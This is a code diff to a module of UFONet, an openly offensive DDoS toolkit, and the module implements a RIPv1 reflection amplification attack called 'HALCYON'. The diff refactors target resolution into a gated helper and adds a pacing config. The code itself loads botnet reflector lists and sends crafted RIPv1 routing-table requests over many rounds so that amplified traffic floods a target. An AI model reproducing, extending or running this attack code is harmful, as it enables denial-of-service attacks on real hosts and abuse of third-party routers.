@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random, socket
 from urllib.parse import urlparse
@@ -24,7 +25,8 @@ except ImportError:
 ripv1_file = "botnet/ripv1.txt"
 
 # UFONet RIPv1 Amplification (HALCYON) - amp factor ~131x (UDP/520, request whole routing table)
-def halcyonize(ip, rounds):
+def halcyonize(ip, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try:
         from core._botnet import load_botnet_file, warn_placeholders
@@ -42,6 +44,7 @@ def halcyonize(ip, rounds):
                    b'\x00\x00\x00\x00'
                    b'\x00\x00\x00\x10')
         for x in range(int(rounds)):
+            cfg.pace()
             n += 1
             print("[Info] [AI] [HALCYON] Tracing 'route' ["+str(n)+"] through legacy routers! -> [SLOWING!]")
             for r in reflectors:
@@ -56,23 +59,13 @@ def halcyonize(ip, rounds):
         print("[Error] [AI] [HALCYON] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class RIPV1(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] RIPv1 Amplification (HALCYON) is ready to fire: [", rounds, "routes ]")
         target = target_host_port(target)[0]
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A")
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [HALCYON] Targeting 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [HALCYON] " + str(_gate))
             return
-        halcyonize(ip, rounds)
+        halcyonize(ip, rounds, cfg)
